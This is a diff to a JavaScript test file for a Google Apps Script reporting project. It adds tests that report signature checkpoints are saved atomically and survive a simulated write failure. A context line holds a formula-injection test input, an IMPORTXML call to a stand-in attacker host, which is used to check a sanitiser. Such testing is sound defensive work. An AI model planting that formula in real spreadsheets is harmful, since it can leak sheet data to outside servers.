@@ -38,6 +38,38 @@ for (const input of ['=IMPORTXML("https://attacker.invalid","//x")', '   =1+1', 
 assert.equal(context.safeSheetValue_('ordinary product'), 'ordinary product');
 assert.equal(context.safeSheetValue_(-125.5), -125.5, 'numeric negatives remain numeric');
 
+// Report signature checkpoints are stored as one JSON property so a failed
+// checkpoint cannot leave only some report tabs marked as current.
+const signatureStore = {};
+const signatureContext = {
+  VFORGE_REPORTS: [{ key: 'filament' }, { key: 'products' }],
+  PropertiesService: {
+    getScriptProperties: () => ({
+      getProperty: key => Object.prototype.hasOwnProperty.call(signatureStore, key) ? signatureStore[key] : null,
+      setProperty: (key, value) => { signatureStore[key] = value; }
+    })
+  },
+  reportSignature_: rows => 'sig:' + JSON.stringify(rows),
+  JSON, Object
+};
+vm.createContext(signatureContext);
+vm.runInContext(['readReportSignatures_', 'getChangedReports_', 'rememberReportSignatures_'].map(extract).join('\n'), signatureContext);
+const signatureData = { filament: [{ id: 'f1' }], products: [{ id: 'p1' }] };
+assert.equal(signatureContext.getChangedReports_(signatureData).length, 2);
+signatureContext.rememberReportSignatures_(signatureData, signatureContext.VFORGE_REPORTS);
+assert.equal(Object.keys(signatureStore).filter(key => key.indexOf('VFORGE_REPORT_SIGNATURE_') === 0).length, 1);
+assert.equal(signatureContext.getChangedReports_(signatureData).length, 0);
+const beforeFailedCheckpoint = signatureStore.VFORGE_REPORT_SIGNATURES;
+signatureContext.PropertiesService.getScriptProperties = () => ({
+  getProperty: key => signatureStore[key] || null,
+  setProperty: () => { throw new Error('simulated property write failure'); }
+});
+assert.throws(() => signatureContext.rememberReportSignatures_({
+  filament: [{ id: 'f2' }], products: [{ id: 'p2' }]
+}, signatureContext.VFORGE_REPORTS), /simulated property write failure/);
+assert.equal(signatureStore.VFORGE_REPORT_SIGNATURES, beforeFailedCheckpoint,
+  'failed atomic checkpoint must leave the previous complete signature map intact');
+
 assert.throws(() => context.requireSyncToken_('wrong'), /Unauthorized/);
 assert.doesNotThrow(() => context.requireSyncToken_(configuredToken));
 configuredToken = '';
